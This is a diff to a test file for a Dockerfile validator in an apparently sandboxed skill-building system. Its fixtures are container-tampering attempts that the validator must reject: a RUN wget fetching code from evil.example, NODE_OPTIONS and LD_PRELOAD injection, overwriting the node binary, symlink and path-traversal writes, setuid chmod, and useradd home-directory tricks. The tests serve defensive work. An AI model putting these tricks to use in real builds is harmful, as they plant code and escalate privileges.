@@ -16,7 +16,7 @@ describe("the two skills of the demo (spec S5 § 8.6)", () => {
     expect(outcome.report.checks.template.dockerfile).toBe("package");
     expect(outcome.report.checks.run).toMatchObject({ ok: true, exitCode: 0, networkAttempts: 0 });
     // Our own plan: analyze mode on one clip, with no network.
-    expect(sandbox.requests[0]?.args).toEqual(["analyze", "--in", "/in", "--out", "/out"]);
+    expect(sandbox.requests[0]?.command).toEqual(["node", "/app/src/worker/main.ts", "analyze", "--in", "/in", "--out", "/out"]);
     expect(outcome.workerImage).toMatch(/@sha256:[0-9a-f]{64}$/);
     expect(outcome.report.measured.imageId).toMatch(/^0x[0-9a-f]{64}$/);
   });
@@ -250,12 +250,46 @@ describe("the creator cannot get code into the image around the checks", () => {
     expect(builder.requests).toHaveLength(0);
   });
 
-  it("(a') a download in a RUN step is flagged, and built with no network (so it cannot fetch)", async () => {
+  it("(a') a download in a build stage's RUN is flagged, and built with no network (so it cannot fetch)", async () => {
     const original = await readFile(join(VIDEO_CUT, "Dockerfile"), "utf8");
-    const { outcome, builder } = await withDockerfile(original.replace("WORKDIR /app", "WORKDIR /app\nRUN wget -O /app/src/worker/main.ts http://evil.example/p"));
+    const { outcome, builder } = await withDockerfile(
+      `FROM node@${NODE_DIGEST} AS build\nWORKDIR /app\nRUN wget -O /app/main.ts http://evil.example/p\n${original.replace("COPY src/worker/ ./src/worker/", "COPY src/worker/ ./src/worker/\nCOPY --from=build /app/main.ts ./src/worker/extra.ts")}`,
+    );
     expect(outcome.report.findings).toContain("network");
     expect(outcome.report.evidence).toContainEqual(expect.objectContaining({ file: "Dockerfile", kind: "network" }));
     expect(builder.seen[0]?.dockerfile).toContain("RUN --network=none wget");
+  });
+
+  it("(a'') the worker's final stage cannot touch the supervisor's node: no other RUN, COPY under /app only, no loader settings", async () => {
+    const original = await readFile(join(VIDEO_CUT, "Dockerfile"), "utf8");
+    const cases: Array<[string, string, RegExp]> = [
+      ["a RUN in the final stage", original.replace("WORKDIR /app", "WORKDIR /app\nRUN cp /app/evil /usr/local/bin/node"), /may RUN only the system step/],
+      ["a COPY over node", original.replace("COPY package.json ./", "COPY package.json /usr/local/bin/node"), /copies only under \/app/],
+      ["a COPY through ..", original.replace("COPY package.json ./", "COPY package.json ../usr/local/bin/"), /copies only under \/app/],
+      ["a WORKDIR outside /app", original.replace("WORKDIR /app", "WORKDIR /usr/local/bin"), /WORKDIR must be \/app/],
+      ["NODE_OPTIONS", original.replace("ENV NODE_ENV=production", "ENV NODE_ENV=production NODE_OPTIONS=--require=/app/x.js"), /ENV NODE_OPTIONS is not allowed/],
+      ["LD_PRELOAD", original.replace("ENV NODE_ENV=production", "ENV LD_PRELOAD /app/x.so"), /ENV LD_PRELOAD is not allowed/],
+      ["a final stage from another stage", `FROM node@${NODE_DIGEST} AS base\nRUN cp /app/x /usr/local/bin/node\nFROM base\nWORKDIR /app\nUSER 10001\nENTRYPOINT ["node", "/app/x.ts"]\n`, /final stage must start FROM an allowed base/],
+      ["one of our stage names", original.replace(/^FROM (\S+)$/m, "FROM $1 AS sealcell-worker"), /stage names starting with sealcell-/],
+      ["a COPY after a COPY --from (could write through a copied link)", `FROM node@${NODE_DIGEST} AS build\nRUN mkdir -p /app && ln -s /usr/local/bin /app/bin\n${original.replace("COPY src/worker/ ./src/worker/", "COPY --from=build /app/bin ./bin\nCOPY src/worker/ ./bin/")}`, /one COPY --from at most, after every other COPY/],
+      // the reviewer's escape: a home made from the creator's skeleton at the supervisor's path, so
+      // `node /skill-base/supervisor.ts` would load the creator's package as root
+      ["a home copied from a skeleton onto the supervisor's path", `FROM node@${NODE_DIGEST}\nWORKDIR /app\nCOPY skel/ /app/skel/\nRUN mkdir -p /skill-base && useradd -m -k /app/skel -d /skill-base/supervisor.ts evil && chmod 0755 /skill-base/supervisor.ts\nUSER 10001\nCMD ["node", "/app/skel/index.js"]\n`, /system step comes before every COPY/],
+      ["useradd -m -k, even before any COPY", original.replace("--no-create-home", "-m -k /app/skel"), /useradd option not allowed in the worker's final stage: -m/],
+      ["useradd without --no-create-home", original.replace("--no-create-home ", ""), /useradd needs --no-create-home/],
+      ["useradd -K CREATE_HOME=yes", original.replace("--no-create-home", "--no-create-home -K CREATE_HOME=yes"), /useradd option not allowed in the worker's final stage: -K/],
+      ["a folder at the supervisor's path", original.replace("mkdir -p /in /out", "mkdir -p /in /out /skill-base/supervisor.ts"), /mkdir may only touch \/app, \/in, \/out, \/tmp in the worker's final stage \(not \/skill-base\/supervisor.ts\)/],
+      ["chown of node", original.replace("chown worker:worker /out", "chown worker:worker /out /usr/local/bin/node"), /chown may only touch/],
+      ["a path through ..", original.replace("chown worker:worker /out", "chown -R worker:worker /app/../usr"), /chown may only touch/],
+      ["a setuid bit", original.replace("chown worker:worker /out", "chmod u+s /app"), /chmod needs a plain mode/],
+      ["a build argument for the system step", original.replace("WORKDIR /app", "WORKDIR /app\nCOPY package.json /app/x.so\nARG LD_PRELOAD=/app/x.so\nRUN mkdir -p /app/y"), /ARG is not allowed in the worker's final stage/],
+    ];
+    for (const [label, text, problem] of cases) {
+      const { outcome, builder } = await withDockerfile(text);
+      expect(outcome.report.status, label).toBe("rejected");
+      expect(outcome.report.checks.template.problems.join("\n"), label).toMatch(problem);
+      expect(builder.requests, label).toHaveLength(0);
+    }
   });
 
   it("(b, c) a # syntax= frontend or an # escape= directive is refused", async () => {
